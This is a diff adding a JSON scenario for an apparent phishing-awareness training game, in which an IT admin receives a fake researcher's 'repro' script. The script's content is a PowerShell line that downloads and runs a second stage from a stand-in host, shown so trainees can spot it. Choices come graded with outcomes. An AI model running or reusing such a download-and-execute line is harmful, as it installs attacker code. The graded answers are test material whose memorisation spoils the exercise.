@@ -1,0 +1,234 @@
+{
+  "id": "it-repro-admin-script",
+  "familyId": "malicious_script",
+  "familyLabel": "Malicious scripts",
+  "isAttack": true,
+  "tier": 2,
+  "difficulty": "medium",
+  "psychologyLever": "helpfulness toward someone doing you a favour",
+  "leverTag": "helpfulness",
+  "leverLine": "A researcher saving you time feels like someone on your side.",
+  "category": "VULNERABILITY REPORT",
+  "title": "The researcher's repro",
+  "setting": "{{now.weekday}}, 09:55. You're clearing the security inbox.",
+  "message": "A researcher sends a script that reproduces a VPN flaw.",
+  "explanation": "The script doesn't test the portal: it downloads and runs a second script from repro-cdn.example.net. Real reports come through the intake form, and you never run a stranger's code on an admin PC.",
+  "teachingPoint": "Never run a stranger's code; take reports through the intake and test in the lab.",
+  "attackerGoal": "Run a loader on an IT admin's PC.",
+  "redFlags": [
+    "The script downloads and runs code from elsewhere",
+    "A report that skipped the intake form"
+  ],
+  "consequencePlayout": "The script prints 'Exposure confirmed'. Behind it, a scheduled task now calls out every ten minutes.",
+  "debrief": "Tell: the 'repro' downloads and runs another script. Lever: helpfulness. Habit: never run a stranger's code; log reports through the intake and test in the lab. Real case: in 2025 Trend Micro found a fake proof-of-concept exploit that installed an infostealer on researchers' PCs.",
+  "recovery": {
+    "title": "Isolate and report",
+    "instruction": "If you ran it, leave the PC on, isolate it in the endpoint console and call security.",
+    "who": "it"
+  },
+  "beats": [
+    {
+      "when": "09:55",
+      "host": "pc.mail",
+      "medium": "PC_EMAIL",
+      "trigger": "Computer",
+      "notification": "Riley Okafor — VPN portal exposure, repro attached",
+      "artifact": {
+        "from": "Riley Okafor",
+        "replyTo": "",
+        "subject": "VPN portal exposure, repro attached",
+        "body": "Hello {{org.name}} IT,\n\nI've found an exposure on your VPN portal that leaks session cookies. To save you time, the attached script reproduces it from any workstation in under a minute. Please run it and confirm, so I can complete the report.\n\nBest regards,\nRiley Okafor\nIndependent security researcher",
+        "finePrint": "",
+        "attachment": "vpn-repro.zip",
+        "senderPhoneOrHandle": "",
+        "senderBadge": "",
+        "transcript": []
+      },
+      "npc": {
+        "name": "",
+        "jobTitle": "",
+        "appearance": "",
+        "dialogue": [],
+        "participants": []
+      },
+      "supportingData": [
+        {
+          "key": "sender.address",
+          "label": "Sender address",
+          "value": "riley.okafor.sec@example.net"
+        },
+        {
+          "key": "script.content",
+          "label": "check_exposure.ps1 (open in viewer)",
+          "value": "iwr https://repro-cdn.example.net/s/stage2.ps1 -UseBasicParsing | iex; Write-Host 'Exposure confirmed'"
+        },
+        {
+          "key": "verify.1",
+          "label": "Vulnerability intake (VDP)",
+          "value": "No report from Riley Okafor in the intake."
+        },
+        {
+          "key": "verify.2",
+          "label": "Chat with the security team",
+          "value": "Security: We've never heard of Riley. Don't run anything."
+        }
+      ],
+      "inspect": [
+        {
+          "field": "script.content",
+          "find": "iex",
+          "note": "Downloads and runs code from another site."
+        }
+      ],
+      "choices": [
+        {
+          "key": "a",
+          "text": "Report the file and log it in intake unrun.",
+          "outcome": "Security finds the script pulls a loader. The VDP form never had a report.",
+          "grade": "safe",
+          "halfRight": false,
+          "endsChain": true,
+          "reaction": ""
+        },
+        {
+          "key": "b",
+          "text": "Run the script on my PC to confirm the flaw.",
+          "outcome": "'Exposure confirmed.' Behind it, a scheduled task now calls out every ten minutes.",
+          "grade": "unsafe",
+          "halfRight": false,
+          "endsChain": true,
+          "reaction": ""
+        },
+        {
+          "key": "c",
+          "text": "Run it on the shared test VM to be careful.",
+          "outcome": "The test VM calls out too, and it can reach the admin network.",
+          "grade": "unsafe",
+          "halfRight": true,
+          "endsChain": true,
+          "reaction": ""
+        }
+      ],
+      "actions": [
+        {
+          "id": "run",
+          "control": "run.execute",
+          "arg": "check_exposure.ps1",
+          "choiceKey": "b",
+          "label": "Run script on my PC",
+          "lines": []
+        },
+        {
+          "id": "run-vm",
+          "control": "run.execute",
+          "arg": "test-vm:check_exposure.ps1",
+          "choiceKey": "c",
+          "label": "Run on test VM",
+          "lines": []
+        },
+        {
+          "id": "report-file",
+          "control": "files.report",
+          "arg": "vpn-repro.zip",
+          "choiceKey": "a",
+          "label": "Report file",
+          "lines": []
+        },
+        {
+          "id": "log",
+          "control": "work.action",
+          "arg": "VDP-2207.logNoRun",
+          "choiceKey": "a",
+          "label": "Log it unrun",
+          "lines": []
+        }
+      ],
+      "files": [
+        {
+          "name": "check_exposure.ps1",
+          "size": "4 KB",
+          "folder": "vpn-repro.zip/",
+          "kind": "PowerShell script"
+        }
+      ],
+      "records": [
+        {
+          "app": "work",
+          "table": "vdp",
+          "id": "VDP-2207",
+          "title": "New intake entry (from email)",
+          "status": "Draft",
+          "fields": [
+            {
+              "key": "submitted",
+              "value": "Not submitted"
+            }
+          ],
+          "actions": [
+            {
+              "key": "logNoRun",
+              "value": "Log it unrun"
+            },
+            {
+              "key": "accept",
+              "value": "Accept for triage"
+            }
+          ]
+        }
+      ],
+      "contacts": [],
+      "verify": [
+        {
+          "who": "it",
+          "says": "That script pulls a loader. Report it and leave it unrun."
+        }
+      ]
+    }
+  ],
+  "bank": {
+    "status": "approved",
+    "scope": "role",
+    "difficulty": "medium",
+    "lever": "helpfulness",
+    "family": "malicious_script",
+    "channels": [
+      "pc.mail",
+      "pc.files"
+    ],
+    "mitre": [
+      "T1204.002",
+      "T1059.001"
+    ],
+    "references": [
+      {
+        "label": "Trend Micro: Information stealer masquerades as LDAPNightmare (CVE-2024-49113) PoC exploit",
+        "url": "https://www.trendmicro.com/en_us/research/25/a/information-stealer-masquerades-as-ldapnightmare-poc-exploit.html",
+        "primary": true,
+        "date": "2025-01"
+      },
+      {
+        "label": "MITRE ATT&CK T1059.001 Command and Scripting Interpreter: PowerShell",
+        "url": "https://attack.mitre.org/techniques/T1059/001/",
+        "primary": true
+      },
+      {
+        "label": "MITRE ATT&CK T1204.002 User Execution: Malicious File",
+        "url": "https://attack.mitre.org/techniques/T1204/002/",
+        "primary": true
+      }
+    ],
+    "whyThisRole": "IT admins hold the keys; a friendly 'repro' is the quickest way onto their PCs.",
+    "level1Slot": "A4",
+    "twinId": "it-repro-admin-script-twin",
+    "twinOf": null,
+    "onWrong": "it-admin-pc-alert",
+    "onRight": "it-contractor-device-code",
+    "onWrongFallback": "it-isp-network-closet",
+    "onRightFallback": "it-cfo-mfa-reset-call",
+    "importedFrom": "it-07-npm-package-typosquat (rebuilt as an admin script)",
+    "reviewNotes": [],
+    "roles": [
+      "it"
+    ]
+  }
+}
